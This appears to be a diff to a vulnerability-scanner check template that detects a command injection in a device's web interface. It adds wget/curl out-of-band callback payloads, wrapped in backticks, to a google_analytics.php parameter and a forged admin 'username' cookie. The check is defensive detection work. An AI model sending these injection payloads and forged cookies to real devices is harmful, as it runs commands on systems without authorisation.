@@ -23,7 +23,8 @@
 #      reflects the request keeps `$()` / `%24%28%29` in place.
 #   2. Blind fallbacks, OOB callback (QoD 97, only when OOB is configured and
 #      step 1 did not fire): the injected command is
-#      `wget -q -O /dev/null http://<oob>/<a>$()<b>` where <a><b> = oob_token,
+#      `wget -q -O /dev/null http://<oob>/<a>$()<b>` (curl if wget is
+#      missing), run from backticks, where <a><b> = oob_token,
 #      first through google_analytics.php (builds that run the command without
 #      echoing it), then through the index.php `username` cookie. The token is
 #      split by an empty $() so only a shell rebuilds the callback path; a
@@ -117,6 +118,9 @@ steps:
     store_as: oobsplit
 
   # Vector 1: google_analytics.php arg, output not echoed by some builds.
+  # Wrapped in `echo `...`` like the NASL / Metasploit payloads: backticks
+  # run whether the device passes `arg` unquoted or inside double quotes
+  # (a bare `|wget` would only run unquoted). wget, else curl, to /dev/null.
   - id: inject-oob-ga
     action: http_request
     method: POST
@@ -131,7 +135,7 @@ steps:
       Content-Type: "application/x-www-form-urlencoded"
       X-Requested-With: "XMLHttpRequest"
       Cookie: "isAdmin=1; username=admin; local_login=1; fw_version=2.11.142"
-    body: "cmd=set&opt=cloud-device-num&arg=0|wget%20-q%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%20%23"
+    body: "cmd=set&opt=cloud-device-num&arg=0|echo%20%60wget%20-q%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%20%7C%7C%20curl%20-s%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%60%20%23"
     store_as: oob_ga
 
   - id: wait-callback-ga
@@ -159,7 +163,7 @@ steps:
     timeout_secs: 10
     condition: "oob_enabled"
     headers:
-      Cookie: "isAdmin=1; username=admin%7Cecho%20%60wget%20-q%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%60; local_login=1"
+      Cookie: "isAdmin=1; username=admin%7Cecho%20%60wget%20-q%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%20%7C%7C%20curl%20-s%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%60; local_login=1"
     store_as: oob_cookie
 
   - id: wait-callback-cookie
